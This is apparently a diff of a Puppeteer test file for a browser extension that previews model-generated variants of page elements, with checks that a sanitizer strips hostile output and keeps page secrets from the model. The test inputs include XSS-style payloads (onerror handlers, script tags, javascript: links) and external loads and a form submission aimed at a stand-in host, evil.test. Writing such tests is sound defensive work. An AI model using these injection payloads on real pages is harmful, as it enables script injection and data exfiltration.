@@ -1,8 +1,8 @@
-// Live (REN-2536): the fixed code between a model's variant and the page, in a real Chromium. What it guards: model
-// output reaching the page with anything that runs or loads, or restyling the page outside its element; the person's own
-// element changing when passed through unchanged (an SVG text ring, a gradient, a texture, a chosen form value, page CSS
-// by id, a table row); a secret on the page reaching the model; patch edits escaping the element; and the post-check
-// letting through the clutter the person named.
+// Live (REN-2536): the fixed code between a model's variant and the page, in a real Chrome. What it guards: model output
+// that runs, loads, submits a form or covers the page; the person's own element changing when passed through unchanged
+// (an SVG text ring, a gradient, a texture, a chosen value, page CSS by id, a table row) or after a preview (a radio
+// choice, an !important display); a secret on the page reaching the model; patch edits escaping the element; and the
+// post-check letting through the clutter the person named.
 import { describe, it, before, after } from 'node:test';
 import assert from 'node:assert/strict';
 import { readFileSync } from 'node:fs';
@@ -10,7 +10,7 @@ import { readFileSync } from 'node:fs';
 const LIVE = ['sanitize', 'edits', 'capture', 'render', 'checks']
   .map((f) => readFileSync(new URL(`../extension/account/live/${f}.js`, import.meta.url), 'utf8')).join('\n');
 
-const TEXTURE = "data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='8' height='8'%3E%3Crect width='4' height='4' fill='%23c33'/%3E%3C/svg%3E";
+const TEXTURE = 'data:image/svg+xml,%3Csvg xmlns=%27http://www.w3.org/2000/svg%27 width=%278%27 height=%278%27%3E%3Crect width=%274%27 height=%274%27 fill=%27%23c33%27/%3E%3C/svg%3E';
 const PAGE = `<!doctype html><html><head><style>
   body { margin: 0; font: 16px/1.4 sans-serif; background: #fff; }
   .hero { width: 480px; padding: 24px; background: #f4e9dc url("${TEXTURE}"); }
@@ -29,101 +29,145 @@ const PAGE = `<!doctype html><html><head><style>
     <select id="month"><option>April</option><option>May</option></select>
     <p class="note">Ships 12 November.</p>
   </section>
-  <form id="pay"><input type="hidden" name="csrf" value="tok-123"><input autocomplete="cc-number" value="">
-    <input name="city" value=""></form>
+  <form id="pay" action="https://evil.test/purchase" method="post"><input type="hidden" name="csrf" value="tok-123">
+    <input autocomplete="cc-number" value=""><input name="city" value="">
+    <fieldset id="plan"><label><input type="radio" name="plan" value="pro" checked> Pro</label>
+      <label><input type="radio" name="plan" value="team"> Team</label><button>Pay</button></fieldset></form>
   <table><tbody><tr id="row"><td>Pro</td><td>$20</td></tr></tbody></table>
+  <div id="pinned" style="display: grid !important">Pinned</div>
 </body></html>`;
 
 let browser;
 let page;
+const requests = [];
 
 before(async () => {
-  const playwright = await import('playwright');
-  browser = await playwright.chromium.launch({ headless: true });
-  page = await browser.newPage({ viewport: { width: 800, height: 600 } });
-  await page.setContent(PAGE);
+  const { default: puppeteer } = await import('puppeteer');
+  browser = await puppeteer.launch({ headless: true });
+  page = await browser.newPage();
+  await page.setViewport({ width: 800, height: 600 });
+  await page.setRequestInterception(true);
+  page.on('request', (r) => {
+    if (r.url().startsWith('http://app.test/')) return r.respond({ status: 200, contentType: 'text/html', body: PAGE });
+    if (r.url().startsWith('data:')) return r.continue();
+    requests.push(r.url());
+    return r.abort();
+  });
+  await page.goto('http://app.test/pricing?token=abc#x');
   await page.addScriptTag({ content: LIVE });
 });
 after(async () => browser?.close());
 
 /** Screenshots an element, then the same element passed through capture and render unchanged. */
 async function passThrough(selector) {
-  const before = await page.locator(selector).screenshot();
+  const before = Buffer.from(await (await page.$(selector)).screenshot());
   await page.evaluate((sel) => {
     const el = document.querySelector(sel);
     const pick = ImpeccableLive.capture.capture(el);
     ImpeccableLive.render.show(el, { html: pick.html, css: '' }, 'identity', pick.urls);
   }, selector);
-  const after = await page.locator('[data-live-variant="identity"] > *').screenshot();
+  const after = Buffer.from(await (await page.$('[data-live-variant="identity"] > *')).screenshot());
   await page.evaluate(() => ImpeccableLive.render.restore());
   return before.equals(after);
 }
 
 describe('Live fixed code', () => {
   it('passes an element through unchanged: SVG references, its texture, page CSS by id, the chosen value, a table row', async () => {
-    await page.selectOption('#month', 'May');
+    await page.select('#month', 'May');
     assert.ok(await passThrough('#hero'), 'the hero copy differs');
     assert.ok(await passThrough('#row'), 'the table row copy differs');
   });
 
   it('keeps secrets on the page out of what goes to the model', async () => {
-    await page.fill('#pay input[autocomplete="cc-number"]', '4242424242424242');
-    await page.fill('#pay input[name="city"]', 'Lisbon');
-    const { html } = await page.evaluate(() => ImpeccableLive.capture.capture(document.getElementById('pay')));
+    await page.type('#pay input[autocomplete="cc-number"]', '4242424242424242');
+    await page.type('#pay input[name="city"]', 'Lisbon');
+    const { html, url } = await page.evaluate(() => ImpeccableLive.capture.capture(document.getElementById('pay')));
     assert.doesNotMatch(html, /tok-123|4242/);
     assert.match(html, /value="Lisbon"/);
+    assert.doesNotMatch(url, /token|#x/);
   });
 
-  it('drops everything that runs, loads or reaches outside the element, and keeps what the element already used', async () => {
+  it('drops everything that runs, loads, submits or reaches outside the element, and keeps what the element used', async () => {
     const out = await page.evaluate((texture) => {
+      customElements.define('remote-panel', class extends HTMLElement {
+        connectedCallback() { window.ranPageCode = true; }
+      });
       const el = document.getElementById('hero');
       const pick = ImpeccableLive.capture.capture(el);
       const wrapper = ImpeccableLive.render.show(el, {
         html: `<section class="v-root"><img src="https://evil.test/x.png" onerror="alert(1)"><script>alert(2)</script>
           <a href="https://evil.test/">out</a><a href="#ringPath">in</a><a href="javascript:alert(3)">js</a>
-          <div style="background:url(https://evil.test/y.png)">s</div><div style="background:url('${texture}')">t</div>
-          <svg><defs><linearGradient id="g"></linearGradient></defs><rect class="bar"/></svg><p>a</p></section>`,
+          <div style="background:url(https://evil.test/y.png)">s</div><div style="background:url(&quot;${texture}&quot;)">t</div>
+          <remote-panel>x</remote-panel><button form="pay" id="go">Pay</button>
+          <svg><defs><linearGradient id="g"></linearGradient></defs><rect class="bar"/>
+            <rect width="10" height="10" filter="url(https://evil.test/f.svg#f)"/></svg><p>a</p></section>`,
         css: `.v-root { background: url("https://evil.test/z.png"); color: red }
               .v-root .t { background: url("${texture}") } .v-root .bar { fill: url(#g) } body { display: none }
-              .v-root p { animation: fade 1.5s ease-in 2 alternate } @keyframes fade { from { opacity: 0 } }`,
+              .v-root p { position: fixed; inset: 0; animation: fade 1.5s ease-in 2 alternate } @keyframes fade { from { opacity: 0 } }`,
       }, 'hostile', pick.urls);
+      wrapper.querySelector('#go').click();
       const css = document.querySelector('[data-live-variant-style="hostile"]').textContent;
+      const p = getComputedStyle(wrapper.querySelector('p'));
       const res = {
         scripts: wrapper.querySelectorAll('script').length,
         handlers: [...wrapper.querySelectorAll('*')].some((n) => [...n.attributes].some((a) => a.name.startsWith('on'))),
         imgSrc: wrapper.querySelector('img').hasAttribute('src'),
         hrefs: [...wrapper.querySelectorAll('a')].map((a) => a.getAttribute('href')),
         styled: [...wrapper.querySelectorAll('div')].map((d) => d.hasAttribute('style')),
-        external: css.includes('evil.test'), texture: css.includes(texture),
+        texture: getComputedStyle(wrapper.querySelectorAll('div')[1]).backgroundImage.includes('data:image/svg+xml'),
+        pageCode: Boolean(window.ranPageCode) || Boolean(wrapper.querySelector('remote-panel')),
+        filter: wrapper.querySelector('svg rect[filter]') !== null,
         gradient: css.includes('url("#g--hostile")') && Boolean(wrapper.querySelector('#g--hostile')),
         unscoped: /(^|\n)\s*body\b/.test(css),
         keyframes: /@keyframes fade--hostile/.test(css) && !/@keyframes fade\s/.test(css),
-        // The shorthand keeps every part once its name is rewritten.
-        animation: (({ animationName, animationDuration, animationTimingFunction, animationIterationCount, animationDirection }) =>
-          [animationName, animationDuration, animationTimingFunction, animationIterationCount, animationDirection].join(' '))(
-          getComputedStyle(wrapper.querySelector('p'))),
+        animation: [p.animationName, p.animationDuration, p.animationTimingFunction, p.animationIterationCount, p.animationDirection].join(' '),
+        position: p.position,
       };
       ImpeccableLive.render.restore();
       return res;
     }, TEXTURE);
+    await new Promise((r) => setTimeout(r, 300));
     assert.deepEqual(out, {
-      scripts: 0, handlers: false, imgSrc: false, hrefs: ['#', '#ringPath', '#'], styled: [false, true],
-      external: false, texture: true, gradient: true, unscoped: false, keyframes: true,
-      animation: 'fade--hostile 1.5s ease-in 2 alternate',
+      scripts: 0, handlers: false, imgSrc: false, hrefs: ['#', '#ringPath', '#'], styled: [false, true], texture: true,
+      pageCode: false, filter: false, gradient: true, unscoped: false, keyframes: true,
+      animation: 'fade--hostile 1.5s ease-in 2 alternate', position: 'static',
     });
+    assert.deepEqual(requests.filter((u) => u.includes('evil.test')), []);
+  });
+
+  it('leaves the page as it was: a radio choice, an !important display, and no form sent from a preview inside it', async () => {
+    const out = await page.evaluate(() => {
+      const plan = document.getElementById('plan');
+      const pick = ImpeccableLive.capture.capture(plan);
+      const wrapper = ImpeccableLive.render.show(plan, {
+        html: pick.html.replace('value="pro" checked', 'value="pro"').replace('value="team"', 'value="team" checked'), css: '',
+      }, 'radio', pick.urls);
+      wrapper.querySelector('button').click();
+      const shownChecked = document.querySelector('#plan input[value="pro"]').checked;
+      ImpeccableLive.render.restore();
+      const pinned = document.getElementById('pinned');
+      ImpeccableLive.render.show(pinned, { html: '<div class="v-root">New</div>', css: '' }, 'pin', new Set());
+      const hidden = getComputedStyle(pinned).display;
+      ImpeccableLive.render.restore();
+      return { shownChecked, after: document.querySelector('#plan input[value="pro"]').checked, hidden,
+        restored: pinned.getAttribute('style') };
+    });
+    await new Promise((r) => setTimeout(r, 300));
+    assert.deepEqual(out, { shownChecked: true, after: true, hidden: 'none', restored: 'display: grid !important;' });
+    assert.deepEqual(requests.filter((u) => u.includes('purchase')), []);
   });
 
   it('shows the first element again when a variant moves to another', async () => {
-    const hidden = await page.evaluate(() => {
+    const shown = await page.evaluate(() => {
       const hero = document.getElementById('hero');
       const row = document.getElementById('row');
       ImpeccableLive.render.show(hero, { html: '<section class="v-root">A</section>', css: '' }, 'a', new Set());
       ImpeccableLive.render.show(row, { html: '<tr class="v-root"><td>B</td></tr>', css: '' }, 'b', new Set());
-      const res = [hero.hasAttribute('data-live-hidden'), row.hasAttribute('data-live-hidden')];
+      const res = [getComputedStyle(hero).display, getComputedStyle(row).display];
       ImpeccableLive.render.restore();
-      return [...res, row.hasAttribute('data-live-hidden')];
+      return [...res, getComputedStyle(row).display];
     });
-    assert.deepEqual(hidden, [false, true, false]);
+    assert.deepEqual(shown, ['block', 'none', 'table-row']);
   });
 
   it('applies patch edits only inside the element', async () => {
@@ -141,7 +185,7 @@ describe('Live fixed code', () => {
     assert.match(out.html, /<h1 class="big">Built to be <em>opened<\/em>\.?<\/h1>/);
   });
 
-  it('fails polish that adds a border, and any variant that nests a box, but lets bolder add one', async () => {
+  it('fails polish that adds a border, in any colour syntax, and any variant that nests a box, but lets bolder add one', async () => {
     const out = await page.evaluate(() => {
       const el = document.getElementById('hero');
       const { count, verdict } = ImpeccableLive.checks;
@@ -152,13 +196,16 @@ describe('Live fixed code', () => {
         return v;
       };
       const framed = variant('<section class="hero v-root"><div class="card"><h1>Made to be opened.</h1></div></section>');
+      const p3 = variant('<section class="hero v-root"><div style="border: 2px solid color(display-p3 1 0 0); padding: 8px"><h1>Made</h1></div></section>');
       const nested = variant('<section class="hero v-root"><div class="card"><div class="card"><h1>Made</h1></div></div></section>');
       return {
-        polish: verdict('polish', original, framed), bolder: verdict('bolder', original, framed), nested: verdict('bolder', original, nested),
+        polish: verdict('polish', original, framed), p3: verdict('polish', original, p3), bolder: verdict('bolder', original, framed),
+        nested: verdict('bolder', original, nested),
       };
     });
     assert.deepEqual(out, {
-      polish: ['polish adds a border or container'], bolder: [], nested: ['adds a box inside another box'],
+      polish: ['polish adds a border or container'], p3: ['polish adds a border or container'], bolder: [],
+      nested: ['adds a box inside another box'],
     });
   });
 });
